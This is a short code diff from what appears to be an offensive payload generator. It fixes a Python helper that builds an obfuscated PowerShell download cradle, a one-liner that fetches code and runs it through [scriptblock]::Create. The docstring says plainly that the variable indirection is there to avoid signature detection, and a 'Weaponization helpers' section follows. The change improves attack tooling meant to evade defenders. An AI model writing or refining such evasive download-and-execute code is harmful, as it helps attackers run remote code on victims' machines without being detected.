@@ -414,8 +414,11 @@ def _obfuscate_cradle_execute(download_expr):
 
     Uses [scriptblock]::Create via a variable to avoid literal
     scriptblock::Create appearing next to the download pattern.
+    The download expression contains semicolons between statements,
+    so it must be wrapped in $() to form a valid subexpression
+    inside the method call parentheses.
     """
-    return f"$s=[scriptblock];$s::Create({download_expr}).Invoke()"
+    return f"$s=[scriptblock];$s::Create($({download_expr})).Invoke()"
 
 
 # ── Weaponization helpers ────────────────────────────────────────────────
